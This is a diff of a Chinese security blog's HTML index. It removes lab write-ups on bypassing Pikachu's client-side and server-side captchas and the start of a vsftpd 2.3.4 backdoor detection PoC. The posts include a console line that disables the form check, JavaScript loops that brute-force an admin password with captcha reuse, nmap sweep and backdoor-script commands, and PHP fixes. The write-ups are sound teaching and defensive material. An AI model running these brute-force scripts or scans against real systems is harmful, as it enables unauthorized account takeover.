-      <a data-url="https://shu278.github.io/2026/11/12/%E8%BF%9C%E7%A8%8B%E6%8E%A7%E5%88%B6%E4%B8%8EWebshell-%E5%8F%8D%E5%BC%B9%E6%9C%A8%E9%A9%AC%E4%B8%8E%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/" data-id="cuidKWkncZT9EvZhggLko4107" data-title="远程控制与 Webshell-反弹木马与一句话木马" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://shu278.github.io/2026/11/12/%E8%BF%9C%E7%A8%8B%E6%8E%A7%E5%88%B6%E4%B8%8EWebshell-%E5%8F%8D%E5%BC%B9%E6%9C%A8%E9%A9%AC%E4%B8%8E%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/" data-id="cuideKx2q2Zp_fsvg15SVPAAu" data-title="远程控制与 Webshell-反弹木马与一句话木马" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -215,7 +860,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://shu278.github.io/2026/11/10/EasyFileSharing-%E6%BA%A2%E5%87%BA%E5%88%A9%E7%94%A8%E4%B8%8EMeterpreter%E4%BC%9A%E8%AF%9D%E5%BB%BA%E7%AB%8B/" data-id="cuidPfqX-2lLGYj98CHRwWWk1" data-title="EasyFileSharing-溢出利用与 Meterpreter 会话建立" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://shu278.github.io/2026/11/10/EasyFileSharing-%E6%BA%A2%E5%87%BA%E5%88%A9%E7%94%A8%E4%B8%8EMeterpreter%E4%BC%9A%E8%AF%9D%E5%BB%BA%E7%AB%8B/" data-id="cuidQBYj9n0soAEhEl9hEAGzB" data-title="EasyFileSharing-溢出利用与 Meterpreter 会话建立" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -264,781 +909,11 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://shu278.github.io/2026/11/09/EasyFileSharing-%E7%BC%93%E5%86%B2%E5%8C%BA%E6%BA%A2%E5%87%BA%E6%BC%8F%E6%B4%9E%E7%9A%84%E6%89%AB%E6%8F%8F%E5%AE%9A%E4%BD%8D%E4%B8%8E%E5%88%A9%E7%94%A8/" data-id="cuid1bDNFpveovGdx01I_WoaT" data-title="EasyFileSharing-缓冲区溢出漏洞的扫描定位与利用" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://shu278.github.io/2026/11/09/EasyFileSharing-%E7%BC%93%E5%86%B2%E5%8C%BA%E6%BA%A2%E5%87%BA%E6%BC%8F%E6%B4%9E%E7%9A%84%E6%89%AB%E6%8F%8F%E5%AE%9A%E4%BD%8D%E4%B8%8E%E5%88%A9%E7%94%A8/" data-id="cuidzyvi8y3PJ3ZiVn5M822z8" data-title="EasyFileSharing-缓冲区溢出漏洞的扫描定位与利用" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
   <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/Exploit-DB/" rel="tag">Exploit-DB</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/Nmap/" rel="tag">Nmap</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/SEH/" rel="tag">SEH</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/searchsploit/" rel="tag">searchsploit</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E6%BC%8F%E6%B4%9E%E6%89%AB%E6%8F%8F/" rel="tag">漏洞扫描</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E7%BC%93%E5%86%B2%E5%8C%BA%E6%BA%A2%E5%87%BA/" rel="tag">缓冲区溢出</a></li></ul>
-
-    </footer>
-  </div>
-  
-</article>
-
-
-
-  
-    <article id="post-Pikachu-验证码绕过-on-client" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
-  <div class="article-meta">
-    <a href="/2026/11/04/Pikachu-%E9%AA%8C%E8%AF%81%E7%A0%81%E7%BB%95%E8%BF%87-on-client/" class="article-date">
-  <time class="dt-published" datetime="2026-11-04T18:40:00.000Z" itemprop="datePublished">2026-11-04</time>
-</a>
-    
-  <div class="article-category">
-    <a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/">网络渗透</a>►<a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/Pikachu%E5%AE%9E%E9%AA%8C/">Pikachu实验</a>
-  </div>
-
-  </div>
-  <div class="article-inner">
-    
-    
-      <header class="article-header">
-        
-  
-    <h1 itemprop="name">
-      <a class="p-name article-title" href="/2026/11/04/Pikachu-%E9%AA%8C%E8%AF%81%E7%A0%81%E7%BB%95%E8%BF%87-on-client/">Pikachu 验证码绕过（on client）</a>
-    </h1>
-  
-
-      </header>
-    
-    <div class="e-content article-entry" itemprop="articleBody">
-      
-        <h2 id="流程"><a href="#流程" class="headerlink" title="流程"></a>流程</h2><h3 id="①-验证码可以直接用鼠标选中"><a href="#①-验证码可以直接用鼠标选中" class="headerlink" title="① 验证码可以直接用鼠标选中"></a>① 验证码可以直接用鼠标选中</h3><p>打开页面，那个验证码可以直接用鼠标选中——它是文字，不是图片。它只是一行字符串，机器能直接读出来，起不到防自动化的作用。</p>
-<h3 id="②-先制造一次失败"><a href="#②-先制造一次失败" class="headerlink" title="② 先制造一次失败"></a>② 先制造一次失败</h3><p>验证码框里填 <code>xxxxx</code>（故意填错），用户名 <code>admin</code>，密码 <code>123456</code>，点 Login。</p>
-<img src="/2026/11/04/Pikachu-%E9%AA%8C%E8%AF%81%E7%A0%81%E7%BB%95%E8%BF%87-on-client/01-client-form-error.png" class="">
-<p><em>图 1　验证码填错，弹出「验证码输入错误！」</em></p>
-<p>页面没有跳转，请求没发出去。</p>
-<h3 id="③-再拆掉拦截"><a href="#③-再拆掉拦截" class="headerlink" title="③ 再拆掉拦截"></a>③ 再拆掉拦截</h3><p>在 Console 里执行：</p>
-<figure class="highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable language_">document</span>.<span class="title function_">getElementById</span>(<span class="string">&#x27;bf_client&#x27;</span>).<span class="property">onsubmit</span> = <span class="literal">null</span>;</span><br></pre></td></tr></table></figure>
-
-<img src="/2026/11/04/Pikachu-%E9%AA%8C%E8%AF%81%E7%A0%81%E7%BB%95%E8%BF%87-on-client/02-bypass-success.png" class="">
-<p><em>图 2　拦截面被拆掉，页面跳转并显示 login success</em></p>
-<p>页面跳转，显示 login success。</p>
-<h3 id="④-爆破"><a href="#④-爆破" class="headerlink" title="④ 爆破"></a>④ 爆破</h3><p>服务器不校验验证码，所以可以完全不提交 <code>vcode</code> 字段，直接连发：</p>
-<figure class="highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">(<span class="title function_">async</span> () =&gt; &#123;</span><br><span class="line">  <span class="keyword">const</span> list = [<span class="string">&#x27;123456&#x27;</span>,<span class="string">&#x27;000000&#x27;</span>,<span class="string">&#x27;abc123&#x27;</span>,<span class="string">&#x27;admin&#x27;</span>,<span class="string">&#x27;password&#x27;</span>,<span class="string">&#x27;12345678&#x27;</span>,<span class="string">&#x27;qwerty&#x27;</span>,<span class="string">&#x27;111111&#x27;</span>];</span><br><span class="line">  <span class="keyword">for</span> (<span class="keyword">let</span> i = <span class="number">0</span>; i &lt; list.<span class="property">length</span>; i++) &#123;</span><br><span class="line">    <span class="keyword">const</span> r = <span class="keyword">await</span> <span class="title function_">fetch</span>(<span class="string">&#x27;bf_client.php&#x27;</span>, &#123;</span><br><span class="line">      <span class="attr">method</span>: <span class="string">&#x27;POST&#x27;</span>,</span><br><span class="line">      <span class="attr">headers</span>: &#123;<span class="string">&#x27;Content-Type&#x27;</span>:<span class="string">&#x27;application/x-www-form-urlencoded&#x27;</span>&#125;,</span><br><span class="line">      <span class="attr">body</span>: <span class="keyword">new</span> <span class="title class_">URLSearchParams</span>(&#123;<span class="attr">username</span>:<span class="string">&#x27;admin&#x27;</span>, <span class="attr">password</span>:list[i], <span class="attr">submit</span>:<span class="string">&#x27;Login&#x27;</span>&#125;)</span><br><span class="line">    &#125;);</span><br><span class="line">    <span class="keyword">const</span> t = <span class="keyword">await</span> r.<span class="title function_">text</span>();</span><br><span class="line">    <span class="variable language_">console</span>.<span class="title function_">log</span>(<span class="string">&#x27;第&#x27;</span>+(i+<span class="number">1</span>)+<span class="string">&#x27;次  &#x27;</span> + list[i] + <span class="string">&#x27;  →  &#x27;</span> + (t.<span class="title function_">includes</span>(<span class="string">&#x27;login success&#x27;</span>) ? <span class="string">&#x27;✓ 正确&#x27;</span> : <span class="string">&#x27;✗ 密码错&#x27;</span>));</span><br><span class="line">  &#125;</span><br><span class="line">&#125;)();</span><br></pre></td></tr></table></figure>
-
-<img src="/2026/11/04/Pikachu-%E9%AA%8C%E8%AF%81%E7%A0%81%E7%BB%95%E8%BF%87-on-client/03-console-bruteforce.png" class="">
-<p><em>图 3　8 次请求连发，第 1 次 <code>123456</code> 就命中</em></p>
-<h2 id="源码分析"><a href="#源码分析" class="headerlink" title="源码分析"></a>源码分析</h2><h3 id="①-验证码由-JS-现场随机生成，明文写进页面那个只读输入框"><a href="#①-验证码由-JS-现场随机生成，明文写进页面那个只读输入框" class="headerlink" title="① 验证码由 JS 现场随机生成，明文写进页面那个只读输入框"></a>① 验证码由 JS 现场随机生成，明文写进页面那个只读输入框</h3><img src="/2026/11/04/Pikachu-%E9%AA%8C%E8%AF%81%E7%A0%81%E7%BB%95%E8%BF%87-on-client/04-createcode-js.png" class="">
-<p><em>图 4　<code>createCode()</code>：随机取 5 位字符，直接赋给输入框的 value</em></p>
-<h3 id="②-比较发生在浏览器里，不是在服务器上"><a href="#②-比较发生在浏览器里，不是在服务器上" class="headerlink" title="② 比较发生在浏览器里，不是在服务器上"></a>② 比较发生在浏览器里，不是在服务器上</h3><img src="/2026/11/04/Pikachu-%E9%AA%8C%E8%AF%81%E7%A0%81%E7%BB%95%E8%BF%87-on-client/05-validate-js.png" class="">
-<p><em>图 5　<code>validate()</code>：拿输入框的值和变量 <code>code</code> 比对，决定是否放行</em></p>
-<h3 id="③-PHP-只读-username-和-password"><a href="#③-PHP-只读-username-和-password" class="headerlink" title="③ PHP 只读 username 和 password"></a>③ PHP 只读 username 和 password</h3><p>整个 PHP 文件里没有出现过 <code>$_POST[&#39;vcode&#39;]</code>。</p>
-<img src="/2026/11/04/Pikachu-%E9%AA%8C%E8%AF%81%E7%A0%81%E7%BB%95%E8%BF%87-on-client/06-php-no-vcode.png" class="">
-<p><em>图 6　<code>bf_client.php</code> 只取 <code>username</code> 和 <code>password</code></em></p>
-<p><strong>结论</strong>：HTML 和 JS 是发给浏览器的，浏览器在攻击者手里，攻击者可以任意篡改。</p>
-<h2 id="修复方法"><a href="#修复方法" class="headerlink" title="修复方法"></a>修复方法</h2><p>服务端自己生成验证码、存 Session、自己比对、比完销毁。</p>
-
-      
-    </div>
-    <footer class="article-footer">
-      <a data-url="https://shu278.github.io/2026/11/04/Pikachu-%E9%AA%8C%E8%AF%81%E7%A0%81%E7%BB%95%E8%BF%87-on-client/" data-id="cuidNA4XxTi9zchKmaXlG1P00" data-title="Pikachu 验证码绕过（on client）" class="article-share-link"><span class="fa fa-share">分享</span></a>
-      
-      
-      
-  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/Pikachu/" rel="tag">Pikachu</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E5%AE%A2%E6%88%B7%E7%AB%AF%E9%AA%8C%E8%AF%81/" rel="tag">客户端验证</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/" rel="tag">暴力破解</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E9%AA%8C%E8%AF%81%E7%A0%81/" rel="tag">验证码</a></li></ul>
-
-    </footer>
-  </div>
-  
-</article>
-
-
-
-  
-    <article id="post-Pikachu-验证码绕过-on-server" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
-  <div class="article-meta">
-    <a href="/2026/11/04/Pikachu-%E9%AA%8C%E8%AF%81%E7%A0%81%E7%BB%95%E8%BF%87-on-server/" class="article-date">
-  <time class="dt-published" datetime="2026-11-04T17:50:00.000Z" itemprop="datePublished">2026-11-04</time>
-</a>
-    
-  <div class="article-category">
-    <a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/">网络渗透</a>►<a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/Pikachu%E5%AE%9E%E9%AA%8C/">Pikachu实验</a>
-  </div>
-
-  </div>
-  <div class="article-inner">
-    
-    
-      <header class="article-header">
-        
-  
-    <h1 itemprop="name">
-      <a class="p-name article-title" href="/2026/11/04/Pikachu-%E9%AA%8C%E8%AF%81%E7%A0%81%E7%BB%95%E8%BF%87-on-server/">Pikachu 验证码绕过（on server）</a>
-    </h1>
-  
-
-      </header>
-    
-    <div class="e-content article-entry" itemprop="articleBody">
-      
-        <h2 id="名词解析"><a href="#名词解析" class="headerlink" title="名词解析"></a>名词解析</h2><ul>
-<li><strong>HTTP 请求</strong>：你点提交，浏览器把填的内容打包发给服务器。你填的内容就是 POST，挂在地址栏上，服务器返回的内容叫 GET。</li>
-<li><strong>Cookie、Session</strong>：Cookie 存在你的浏览器里，是你的编号、手牌；Session 存在服务器上，浏览器只拿一个编号去认领对应的内容。</li>
-</ul>
-<p>验证码从生成到被复用的六步时间线：</p>
-<img src="/2026/11/04/Pikachu-%E9%AA%8C%E8%AF%81%E7%A0%81%E7%BB%95%E8%BF%87-on-server/01-vcode-timeline.png" class="">
-<p><em>图 1　验证码从生成到被复用的六步</em></p>
-<h2 id="流程"><a href="#流程" class="headerlink" title="流程"></a>流程</h2><h3 id="1-F12-→-Application-→-查看-Cookies"><a href="#1-F12-→-Application-→-查看-Cookies" class="headerlink" title="1. F12 → Application → 查看 Cookies"></a>1. F12 → Application → 查看 Cookies</h3><img src="/2026/11/04/Pikachu-%E9%AA%8C%E8%AF%81%E7%A0%81%E7%BB%95%E8%BF%87-on-server/05-cookie-vcode.jpeg" class="">
-<p><em>图 2　Cookie 里躺着明文的验证码答案</em></p>
-<p>发现验证码的答案被明文写进 Cookie 发回前端。</p>
-<p>在 username 填 admin，密码随便填，填验证码，点一次 Login，密码错误后，浏览器就会整页重载；新页面里那张验证码图片也会被重新请求，服务器顺手把验证码换掉。但第二次按原来的验证码提交时，码确实已经过期了，所以看到「验证码输入错误」。</p>
-<table>
-<thead>
-<tr>
-<th>动作</th>
-<th>具体做什么</th>
-<th>你在看什么</th>
-</tr>
-</thead>
-<tbody><tr>
-<td>① 先立判据</td>
-<td>故意填一个乱码当验证码，点提交</td>
-<td>记住服务器那句「验证码输入错误哦！」。它存在，说明服务器确实在校验；没有这句，就是另一回事</td>
-</tr>
-<tr>
-<td>② 先把请求固定住</td>
-<td>用抓包工具（BP）把请求拦下来，不发出去；<br>或者用 F12 控制台的 <code>fetch</code> 发送请求，因为这种方式不会让页面重载</td>
-<td>目的是不让那张图被重新请求，让服务器手里那个码保持不变</td>
-</tr>
-<tr>
-<td>③ 重放</td>
-<td>同一个码，改密码，连发 8 次</td>
-<td>服务器有没有第二次说出「验证码输入错误」</td>
-</tr>
-</tbody></table>
-<h3 id="2-在-F12-的控制台（console）写脚本"><a href="#2-在-F12-的控制台（console）写脚本" class="headerlink" title="2. 在 F12 的控制台（console）写脚本"></a>2. 在 F12 的控制台（console）写脚本</h3><p>执行脚本：</p>
-<figure class="highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line">(<span class="title function_">async</span> () =&gt; &#123;</span><br><span class="line">  <span class="keyword">const</span> vc = <span class="string">&#x27;pifd3y&#x27;</span>;</span><br><span class="line">  <span class="keyword">const</span> list = [<span class="string">&#x27;123456&#x27;</span>,<span class="string">&#x27;000000&#x27;</span>,<span class="string">&#x27;abc123&#x27;</span>,<span class="string">&#x27;admin&#x27;</span>,<span class="string">&#x27;password&#x27;</span>,<span class="string">&#x27;12345678&#x27;</span>,<span class="string">&#x27;qwerty&#x27;</span>,<span class="string">&#x27;111111&#x27;</span>];</span><br><span class="line">  <span class="keyword">for</span> (<span class="keyword">let</span> i = <span class="number">0</span>; i &lt; list.<span class="property">length</span>; i++) &#123;</span><br><span class="line">    <span class="keyword">const</span> r = <span class="keyword">await</span> <span class="title function_">fetch</span>(location.<span class="property">pathname</span>, &#123;</span><br><span class="line">      <span class="comment">// fetch 是「在页面后台发一个请求」，页面不重新加载</span></span><br><span class="line">      <span class="attr">method</span>: <span class="string">&#x27;POST&#x27;</span>,     <span class="comment">// 用 POST，和点 Login 一样</span></span><br><span class="line">      <span class="attr">headers</span>: &#123;<span class="string">&#x27;Content-Type&#x27;</span>:<span class="string">&#x27;application/x-www-form-urlencoded&#x27;</span>&#125;,</span><br><span class="line">      <span class="attr">body</span>: <span class="keyword">new</span> <span class="title class_">URLSearchParams</span>(&#123;<span class="attr">username</span>:<span class="string">&#x27;admin&#x27;</span>, <span class="attr">password</span>:list[i], <span class="attr">vcode</span>:vc, <span class="attr">submit</span>:<span class="string">&#x27;Login&#x27;</span>&#125;)</span><br><span class="line">    &#125;);</span><br><span class="line">    <span class="keyword">const</span> t = <span class="keyword">await</span> r.<span class="title function_">text</span>();</span><br><span class="line">    <span class="keyword">if</span> (t.<span class="title function_">includes</span>(<span class="string">&#x27;验证码输入错误&#x27;</span>)) &#123; <span class="variable language_">console</span>.<span class="title function_">log</span>(<span class="string">&#x27;码失效了，刷新页面重新看图再来&#x27;</span>); <span class="keyword">return</span>; &#125;</span><br><span class="line">    <span class="variable language_">console</span>.<span class="title function_">log</span>(<span class="string">&#x27;第&#x27;</span> + (i+<span class="number">1</span>) + <span class="string">&#x27;次  &#x27;</span> + vc + <span class="string">&#x27; / &#x27;</span> + list[i] + <span class="string">&#x27;  →  &#x27;</span> + (t.<span class="title function_">includes</span>(<span class="string">&#x27;login success&#x27;</span>) ? <span class="string">&#x27;✓ 正确&#x27;</span> : <span class="string">&#x27;✗ 密码错&#x27;</span>));</span><br><span class="line">  &#125;</span><br><span class="line">&#125;)();</span><br></pre></td></tr></table></figure>
-
-<p>把「点按钮」换成了「发请求」，所以绕过了「提交就换码」这个副作用。</p>
-<p>结果：</p>
-<img src="/2026/11/04/Pikachu-%E9%AA%8C%E8%AF%81%E7%A0%81%E7%BB%95%E8%BF%87-on-server/04-console-8-attempts.jpeg" class="">
-<p><em>图 3　同一个验证码连发 8 次请求</em></p>
-<ul>
-<li>同一个验证码被用了 <strong>8 次</strong>，服务端一次都没要求更换，也未销毁，8 行输出里，从头到尾没有一行提示「验证码错误」。</li>
-<li>每次请求都走完了「验证码校验 → 查数据库」流程，不是被拦掉的。</li>
-</ul>
-<p><strong>&#x3D;&#x3D;》密码就是 <code>123456</code></strong></p>
-<h2 id="分析码源"><a href="#分析码源" class="headerlink" title="分析码源"></a>分析码源</h2><p>源码文件：<code>E:\phpstudy_pro\WWW\pikachu\vul\burteforce\bf_server.php</code></p>
-<p>服务器执行 <code>showvcode.php</code> 生成的那张图，验证码是这样来的：</p>
-<img src="/2026/11/04/Pikachu-%E9%AA%8C%E8%AF%81%E7%A0%81%E7%BB%95%E8%BF%87-on-server/02-showvcode-source.jpeg" class="">
-<p><em>图 4　showvcode.php 源码</em></p>
-<p>打开 session，前端随机生成 6 位，存进 Session。</p>
-<p><strong>漏洞 1</strong>：服务端将验证码字符串以明文 COOKIE 的方式给了前端。</p>
-<p>验证码的校验：</p>
-<img src="/2026/11/04/Pikachu-%E9%AA%8C%E8%AF%81%E7%A0%81%E7%BB%95%E8%BF%87-on-server/03-check-source.png" class="">
-<p><em>图 5　登录处对验证码的校验</em></p>
-<p><strong>漏洞 2</strong>：验证码校验完后并没有销毁。</p>
-<h2 id="修改码源"><a href="#修改码源" class="headerlink" title="修改码源"></a>修改码源</h2><h3 id="1-校验完立刻销毁"><a href="#1-校验完立刻销毁" class="headerlink" title="1. 校验完立刻销毁"></a>1. 校验完立刻销毁</h3><figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 改后</span></span><br><span class="line"><span class="keyword">if</span> (<span class="title function_ invoke__">strtolower</span>(<span class="variable">$_POST</span>[<span class="string">&#x27;vcode&#x27;</span>]) !== <span class="title function_ invoke__">strtolower</span>(<span class="variable">$_SESSION</span>[<span class="string">&#x27;vcode&#x27;</span>])) &#123;</span><br><span class="line">    <span class="keyword">unset</span>(<span class="variable">$_SESSION</span>[<span class="string">&#x27;vcode&#x27;</span>]);                       <span class="comment">// 错了也销毁，防止无限猜码</span></span><br><span class="line">    <span class="variable">$html</span> .= <span class="string">&quot;&lt;p class=&#x27;notice&#x27;&gt;验证码输入错误哦！&lt;/p&gt;&quot;</span>;</span><br><span class="line">&#125;<span class="keyword">else</span>&#123;</span><br><span class="line">    <span class="keyword">unset</span>(<span class="variable">$_SESSION</span>[<span class="string">&#x27;vcode&#x27;</span>]);                       <span class="comment">// 通过立刻销毁：一码一用</span></span><br><span class="line">    <span class="comment">// ……其余登录逻辑不变</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-
-<h3 id="2-把答案明文发给浏览器，必须删"><a href="#2-把答案明文发给浏览器，必须删" class="headerlink" title="2. 把答案明文发给浏览器，必须删"></a>2. 把答案明文发给浏览器，必须删</h3><figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="title function_ invoke__">setcookie</span>(<span class="string">&#x27;bf[vcode]&#x27;</span>, <span class="variable">$_SESSION</span>[<span class="string">&#x27;vcode&#x27;</span>]);</span><br></pre></td></tr></table></figure>
-
-<h3 id="3-加失败计数"><a href="#3-加失败计数" class="headerlink" title="3. 加失败计数"></a>3. 加失败计数</h3><figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 登录失败的分支里</span></span><br><span class="line"><span class="variable">$_SESSION</span>[<span class="string">&#x27;bf_fail&#x27;</span>] = (<span class="variable">$_SESSION</span>[<span class="string">&#x27;bf_fail&#x27;</span>] ?? <span class="number">0</span>) + <span class="number">1</span>;</span><br><span class="line"><span class="keyword">if</span> (<span class="variable">$_SESSION</span>[<span class="string">&#x27;bf_fail&#x27;</span>] &gt;= <span class="number">5</span>) &#123;</span><br><span class="line">    <span class="variable">$html</span> .= <span class="string">&quot;&lt;p class=&#x27;notice&#x27;&gt;失败次数过多，请 10 分钟后再试&lt;/p&gt;&quot;</span>;</span><br><span class="line">    <span class="comment">// 实际项目里这里应该记录 IP + 时间，锁定 10 分钟</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-
-<blockquote>
-<p>本文实验仅在自己的本地 Pikachu 靶场中进行。</p>
-</blockquote>
-
-      
-    </div>
-    <footer class="article-footer">
-      <a data-url="https://shu278.github.io/2026/11/04/Pikachu-%E9%AA%8C%E8%AF%81%E7%A0%81%E7%BB%95%E8%BF%87-on-server/" data-id="cuidSCq0HhX34s5p29UJaVmew" data-title="Pikachu 验证码绕过（on server）" class="article-share-link"><span class="fa fa-share">分享</span></a>
-      
-      
-      
-  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/Pikachu/" rel="tag">Pikachu</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/Session/" rel="tag">Session</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/" rel="tag">暴力破解</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E9%AA%8C%E8%AF%81%E7%A0%81/" rel="tag">验证码</a></li></ul>
-
-    </footer>
-  </div>
-  
-</article>
-
-
-
-  
-    <article id="post-vsftpd-笑脸漏洞检测PoC" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
-  <div class="article-meta">
-    <a href="/2026/11/02/vsftpd-%E7%AC%91%E8%84%B8%E6%BC%8F%E6%B4%9E%E6%A3%80%E6%B5%8BPoC/" class="article-date">
-  <time class="dt-published" datetime="2026-11-02T23:30:00.000Z" itemprop="datePublished">2026-11-02</time>
-</a>
-    
-  <div class="article-category">
-    <a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/">网络渗透</a>
-  </div>
-
-  </div>
-  <div class="article-inner">
-    
-    
-      <header class="article-header">
-        
-  
-    <h1 itemprop="name">
-      <a class="p-name article-title" href="/2026/11/02/vsftpd-%E7%AC%91%E8%84%B8%E6%BC%8F%E6%B4%9E%E6%A3%80%E6%B5%8BPoC/">vsftpd 2.3.4「笑脸漏洞」检测 PoC</a>
-    </h1>
-  
-
-      </header>
-    
-    <div class="e-content article-entry" itemprop="articleBody">
-      
-        <p><em>CVE-2011-2523 &#x2F; BID 48539 ｜ Kali + Metasploitable2</em></p>
-<h2 id="一、要验证什么"><a href="#一、要验证什么" class="headerlink" title="一、要验证什么"></a>一、要验证什么</h2><p>vsftpd 2.3.4 的 <code>str.c</code> 里有一行与程序功能无关的代码，只看用户名里有没有 <code>:</code>（0x3a）和 <code>)</code>（0x29）；P10 说命中后 6200 端口绑定 <code>/bin/sh</code>，且是 root 权限；PoC 证明存在即可，6200 开放就到头。</p>
-<p>据此分三步验：21 端口是不是 2.3.4；发完笑脸，6200 是否从不通变通；连上后执行 <code>id</code>，是不是 root。三条都成立，才叫漏洞存在。</p>
-<h2 id="二、环境与靶机定位"><a href="#二、环境与靶机定位" class="headerlink" title="二、环境与靶机定位"></a>二、环境与靶机定位</h2><table>
-<thead>
-<tr>
-<th>项目</th>
-<th>值</th>
-</tr>
-</thead>
-<tbody><tr>
-<td>Kali（攻击机）</td>
-<td>192.168.64.4</td>
-</tr>
-<tr>
-<td>Metasploitable2（靶机）</td>
-<td>192.168.64.3</td>
-</tr>
-<tr>
-<td>网络</td>
-<td>同一网段，可互 ping</td>
-</tr>
-</tbody></table>
-<p>靶机全程没有登录，只靠端口扫描定位——能登进去看就不叫扫描了。</p>
-<p>一条命令扫整个网段：</p>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap -p 21 --open 192.168.64.0/24</span><br></pre></td></tr></table></figure>
-
-<p>只有一台开着 21：</p>
-<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">Nmap scan report for 192.168.64.3</span><br><span class="line">21/tcp open  ftp</span><br><span class="line">MAC Address: 08:00:27:5E:E9:90 (Oracle VirtualBox virtual NIC)</span><br></pre></td></tr></table></figure>
-
-<p>MAC 前缀 <code>08:00:27</code> 属于 VirtualBox，可以顺带确认这是一台虚拟靶机。</p>
-<img src="/2026/11/02/vsftpd-%E7%AC%91%E8%84%B8%E6%BC%8F%E6%B4%9E%E6%A3%80%E6%B5%8BPoC/01-nmap-discovery.png" class="">
-<p><em>图 1　<code>nmap -p 21 --open</code> 扫出靶机 192.168.64.3</em></p>
-<h2 id="三、路径一：指定的-NSE-脚本"><a href="#三、路径一：指定的-NSE-脚本" class="headerlink" title="三、路径一：指定的 NSE 脚本"></a>三、路径一：指定的 NSE 脚本</h2><p>参考的命令是：</p>
-<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Nmap --script ftp-vsftpd-backdoor 192.168.64.129</span><br></pre></td></tr></table></figure>
-
-<p>我把地址换成靶机，并加 <code>-p 21</code> 只测 FTP，结果一样但快得多：</p>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap --script ftp-vsftpd-backdoor -p 21 192.168.64.3</span><br></pre></td></tr></table></figure>
-
-<p>输出节选：</p>
